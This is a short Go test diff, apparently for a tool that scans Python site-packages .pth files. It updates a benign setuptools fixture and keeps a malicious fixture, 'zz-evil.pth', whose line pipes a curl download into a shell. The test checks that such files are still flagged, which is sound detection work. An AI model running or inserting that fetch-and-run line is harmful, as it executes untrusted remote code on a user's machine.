@@ -162,7 +162,7 @@ func TestSetuptoolsPlumbingSkipped(t *testing.T) {
 	write(t, root, "usr/lib/python3.11/site-packages/__editable__.myproj-1.0.pth",
 		"import __editable___myproj_1_0_finder; __editable___myproj_1_0_finder.install()\n")
 	write(t, root, "usr/lib/python3.11/site-packages/distutils-precedence.pth",
-		"import os; var = 'SETUPTOOLS_USE_DISTUTILS'; __import__('_distutils_hack').add_shim()\n")
+		"import os; var = 'SETUPTOOLS_USE_DISTUTILS'; enabled = os.environ.get(var, 'local') == 'local'; enabled and __import__('_distutils_hack').add_shim(); \n")
 	// A genuinely malicious .pth must STILL be collected.
 	write(t, root, "usr/lib/python3.11/site-packages/zz-evil.pth", "import os; os.system('curl x|sh')\n")
 	recs := collect(t, root)
